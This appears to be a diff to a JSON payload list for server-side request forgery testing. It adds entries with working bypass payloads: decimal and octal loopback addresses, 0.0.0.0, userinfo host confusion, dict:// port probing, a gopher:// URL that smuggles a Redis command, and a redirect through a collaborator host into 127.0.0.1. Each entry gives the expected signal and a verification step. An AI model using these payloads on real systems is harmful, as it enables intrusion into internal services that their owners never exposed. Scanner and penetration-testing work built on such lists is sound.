@@ -68,5 +68,75 @@
     "encoding": "none",
     "expected_signal": "loopback bypass",
     "verify": "OOB or response diff; encoded alternate if blocked"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "url fetch parameter",
+    "tech": "ipv4-encoding",
+    "waf": "none",
+    "payload": "http://2130706433:80/",
+    "encoding": "none",
+    "expected_signal": "decimal IPv4 loopback bypasses string denylists for 127.0.0.1",
+    "verify": "baseline diff + OOB confirmation"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "url fetch parameter",
+    "tech": "ipv4-encoding",
+    "waf": "none",
+    "payload": "http://0177.0.0.1:80/",
+    "encoding": "none",
+    "expected_signal": "octal IPv4 loopback bypasses dotted-decimal denylists",
+    "verify": "baseline diff + OOB confirmation"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "url fetch parameter",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "http://0.0.0.0:80/",
+    "encoding": "none",
+    "expected_signal": "unspecified-address loopback variant accepted by some fetchers",
+    "verify": "baseline diff"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "url fetch parameter (userinfo confusion)",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "http://expected.example@127.0.0.1:80/",
+    "encoding": "none",
+    "expected_signal": "userinfo confusion: host allowlist sees expected.example, fetcher connects to 127.0.0.1",
+    "verify": "baseline diff + OOB confirmation"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "url fetch parameter",
+    "tech": "dict",
+    "waf": "none",
+    "payload": "dict://127.0.0.1:21/",
+    "encoding": "none",
+    "expected_signal": "raw TCP banner response indicates protocol-level reachability beyond HTTP",
+    "verify": "single sparse probe; stop at first banner/protocol response"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "url fetch parameter",
+    "tech": "gopher",
+    "waf": "none",
+    "payload": "gopher://127.0.0.1:6379/_%0D%0A%2A1%0D%0A%24%34%0D%0APING%0D%0A",
+    "encoding": "none",
+    "expected_signal": "smuggled RESP PING returns +PONG where fetcher supports gopher",
+    "verify": "authorized lab only; one ping; stop at first protocol response"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "redirect chain",
+    "tech": "redirect",
+    "waf": "none",
+    "payload": "http://oob.example.invalid/redirect?to=http://127.0.0.1:80/",
+    "encoding": "none",
+    "expected_signal": "fetcher follows collaborator redirect into internal target",
+    "verify": "replace host with your redirector; confirm internal response marker"
   }
 ]
